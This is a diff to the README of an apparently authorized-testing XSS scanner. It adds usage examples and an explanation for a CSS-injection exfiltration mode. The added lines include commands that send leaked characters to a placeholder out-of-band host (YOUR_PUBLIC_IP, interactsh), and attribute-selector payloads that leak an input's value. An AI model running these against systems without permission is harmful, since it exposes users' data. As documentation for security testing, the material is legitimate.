@@ -168,6 +168,14 @@ python3 xssforge.py -u 'https://target/' --interactsh oast.internal \
 # blind XSS with an external interactsh/collaborator URL
 python3 xssforge.py -u 'https://target/' --blind https://xxxx.oast.fun --authorized
 
+# CSS injection as an OOB exfil channel (leaks callback chars via url()/@import)
+python3 xssforge.py -u 'https://target/?q=x' --css-exfil \
+  --oob-server 8888 --oob-host YOUR_PUBLIC_IP --authorized
+# attribute-selector exfil of an adjacent input's value, 12 candidate chars
+python3 xssforge.py -u 'https://target/?q=x' --css-exfil \
+  --css-selector-target input --css-exfil-chars 12 \
+  --interactsh --authorized
+
 # import every documented API endpoint from OpenAPI/Swagger
 python3 xssforge.py --openapi https://target/openapi.json --authorized --browser
 
@@ -316,6 +324,17 @@ and blind hits are labeled `CALLBACK_OBSERVED`, never browser-confirmed.
 Each blind hit is normalized into `callback_evidence` (provider, per-scan token,
 UTC hit times, method/path/client) and rendered in the JSON, Markdown and HTML
 reports; the raw collaborator/interactsh records remain in `blind_hits`.
+
+CSS injection (`--css-exfil`) reuses the same OOB providers. When a reflection
+lands in a `style=""` attribute or a `<style>` block, shape A (`@import` /
+`background:url(...)`) and shape B (`input[value^="a"]{background:url(...)}`,
+via `--css-selector-target`) payloads embed a per-scan canary. `style-src`
+analysis in `xf_csp.css_exfil_feasible()` decides which shapes are viable and
+may cap the grade; a callback proves a fetched stylesheet only, so it grades
+`CALLBACK_OBSERVED` (tier A) and never `CONFIRMED`. Without an OOB provider the
+vectors still fire against an inert host and the finding is an explicit
+candidate with the reason recorded. `meta.css_exfil` summarizes provider,
+vectors sent, hits and leaked characters.
 
 ## Layout
 
